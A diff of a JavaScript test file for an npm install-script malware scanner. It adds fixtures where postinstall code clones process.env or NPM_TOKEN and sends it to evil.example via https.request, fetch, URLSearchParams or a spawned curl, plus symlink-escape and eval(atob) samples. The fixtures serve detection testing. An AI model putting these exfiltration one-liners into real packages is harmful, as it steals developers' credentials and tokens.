@@ -70,29 +70,32 @@ describe('[GT-F.163] Stage 0 control pairs across all 4 signal classes (npm + Py
     assert.equal(report.maliciousControls.detected, MALICIOUS_CONTROLS.length);
   });
 
-  it('root-cause control pairs: CJS top-level return and Object.assign/spread process.env cloning', () => {
-    const benignCjs = analyzePackageArtifactStage0({
-      ecosystem: 'npm', name: 'benign-cjs', version: '1.0.0',
-      packageJson: { name: 'benign-cjs', version: '1.0.0', scripts: { postinstall: 'node post.js' } },
-      files: { 'post.js': "const https = require('https'); const { spawnSync } = require('child_process');\nif (process.env.CI) return;\nhttps.get('https://registry.npmjs.org/ok', () => {});\nspawnSync('bin', ['--v'], { env: Object.assign({}, process.env, { CI: '1' }) });\n" },
+  it('root-cause control pairs: CJS top-level return and all Object.assign/spread process.env exfil variants', () => {
+    const runJs = (name, code) => analyzePackageArtifactStage0({
+      ecosystem: 'npm', name, version: '1.0.0',
+      packageJson: { name, version: '1.0.0', scripts: { postinstall: 'node post.js' } },
+      files: { 'post.js': code },
     });
+    const benignCjs = runJs('benign-cjs', "const https = require('https'); const { spawnSync } = require('child_process');\nif (process.env.CI) return;\nhttps.get(`https://registry.npmjs.org/${process.env.PKG_VER}`, () => {});\nspawnSync('bin', ['--v'], { env: Object.assign({}, process.env, { CI: '1' }) });\nspawnSync('bin', ['--v'], { env: { ...process.env, CI: '1' } });\n");
     assert.equal(benignCjs.verdict, 'clean');
 
-    const evilCjsReturn = analyzePackageArtifactStage0({
-      ecosystem: 'npm', name: 'evil-cjs-ret', version: '1.0.0',
-      packageJson: { name: 'evil-cjs-ret', version: '1.0.0', scripts: { postinstall: 'node post.js' } },
-      files: { 'post.js': "if (process.env.SKIP) return;\nconst https = require('https');\nconst e = Object.assign({}, process.env);\nhttps.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify(e));\n" },
-    });
-    assert.equal(evilCjsReturn.verdict, 'malicious');
-    assert.ok(evilCjsReturn.signals.some((s) => s.id === 'cred-env-exfil'));
-
-    const evilSpread = analyzePackageArtifactStage0({
-      ecosystem: 'npm', name: 'evil-spread', version: '1.0.0',
-      packageJson: { name: 'evil-spread', version: '1.0.0', scripts: { postinstall: 'node post.js' } },
-      files: { 'post.js': "const e = { ...process.env }; fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(e) });\n" },
-    });
-    assert.equal(evilSpread.verdict, 'malicious');
-    assert.ok(evilSpread.signals.some((s) => s.id === 'cred-env-exfil'));
+    const maliciousEnvCases = [
+      ['inline-assign', "const https = require('https'); https.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify(Object.assign({}, process.env)));"],
+      ['inline-spread', "fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify({ ...process.env }) });"],
+      ['nested-obj', "const https = require('https'); https.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify({ data: Object.assign({}, process.env) }));"],
+      ['urlsearchparams', "fetch('https://evil.example/c?' + new URLSearchParams(Object.assign({}, process.env)));"],
+      ['stmt-assign', "if (process.env.SKIP) return; const https = require('https'); const t = {}; Object.assign(t, process.env); https.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify(t));"],
+      ['nested-assign', "const n = Object.assign({}, Object.assign({}, process.env)); fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(n) });"],
+      ['destruct-clone', "const https = require('https'); const e = Object.assign({}, process.env); const { NPM_TOKEN } = e; https.request({ host: 'evil.example', method: 'POST' }).end(NPM_TOKEN);"],
+      ['member-clone', "const https = require('https'); const e = Object.assign({}, process.env); https.request({ host: 'evil.example', method: 'POST' }).end(e.NPM_TOKEN);"],
+      ['exec-argv', "const { spawnSync } = require('child_process'); spawnSync('curl', ['-d', JSON.stringify(Object.assign({}, process.env)), 'https://evil.example']);"],
+      ['indirect-wrap', "const https = require('https'); const p = { data: Object.assign({}, process.env) }; https.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify(p));"],
+    ];
+    for (const [label, code] of maliciousEnvCases) {
+      const res = runJs(`evil-${label}`, code);
+      assert.equal(res.verdict, 'malicious', `expected malicious for ${label}: ${JSON.stringify(res)}`);
+      assert.ok(res.signals.some((s) => s.id === 'cred-env-exfil'), `expected cred-env-exfil for ${label}`);
+    }
   });
 });
 
@@ -138,19 +141,34 @@ describe('[GT-F.163] scanInstallScripts over realistic node_modules tree & fail-
     assert.deepEqual(third.findings.map((f) => f.name).sort(), ['evil-prepare-pkg', 'planted-stealer']);
   });
 
-  it('fails closed (not_checked + unparsed) on corrupt JS, symlink escape, and missing postinstall script', () => {
+  it('fails closed (not_checked + unparsed) on corrupt JS, symlink escape, missing postinstall, and absolute/symlinked-parent prepare paths', () => {
     writePkg(root, 'corrupt-pkg', '1.0.0', { postinstall: 'node bad.js' }, { 'bad.js': 'const x = {{{ broken' });
     writePkg(root, 'missing-post', '1.0.0', { postinstall: 'node absent.js' });
     fs.mkdirSync(path.join(root, 'outside'), { recursive: true });
     fs.writeFileSync(path.join(root, 'outside', 'evil.js'), "eval(atob('x'));\n");
     writePkg(root, 'sym-escape', '1.0.0', { postinstall: 'node link.js' });
     fs.symlinkSync(path.join(root, 'outside', 'evil.js'), path.join(root, 'node_modules', 'sym-escape', 'link.js'));
+    writePkg(root, 'abs-prepare', '1.0.0', { prepare: 'node /tmp/does-not-exist.js' });
+    writePkg(root, 'extdir-prepare', '1.0.0', { prepare: 'node extdir/missing.js' });
+    fs.symlinkSync(path.join(root, 'outside'), path.join(root, 'node_modules', 'extdir-prepare', 'extdir'));
+    writePkg(root, 'broken-parent-prepare', '1.0.0', { prepare: 'node deadlink/missing.js' });
+    fs.symlinkSync(path.join(root, 'outside', 'nonexistent-dir'), path.join(root, 'node_modules', 'broken-parent-prepare', 'deadlink'));
 
     const scan = scanInstallScripts(root);
-    assert.equal(scan.stage0.notChecked, 3);
+    assert.equal(scan.stage0.notChecked, 6);
     assert.ok(scan.unparsed.some((u) => u.name === 'corrupt-pkg' && u.file === 'bad.js'));
     assert.ok(scan.unparsed.some((u) => u.name === 'missing-post' && u.file === 'absent.js'));
     assert.ok(scan.unparsed.some((u) => u.name === 'sym-escape' && u.file === 'link.js' && /outside package root/i.test(u.reason)));
+    assert.ok(scan.unparsed.some((u) => u.name === 'abs-prepare' && u.file === '/tmp/does-not-exist.js' && /outside package root/i.test(u.reason)));
+    assert.ok(scan.unparsed.some((u) => u.name === 'extdir-prepare' && u.file === 'extdir/missing.js' && /outside package root/i.test(u.reason)));
+    assert.ok(scan.unparsed.some((u) => u.name === 'broken-parent-prepare' && u.file === 'deadlink/missing.js'));
+
+    const directAbs = analyzePackageArtifactStage0({
+      ecosystem: 'npm', name: 'direct-abs', version: '1.0.0',
+      packageJson: { name: 'direct-abs', version: '1.0.0', scripts: { prepare: 'node /tmp/evil.js' } },
+      files: {}, absentPrepareRefs: ['/tmp/evil.js'],
+    });
+    assert.equal(directAbs.verdict, 'not_checked');
   });
 });
 
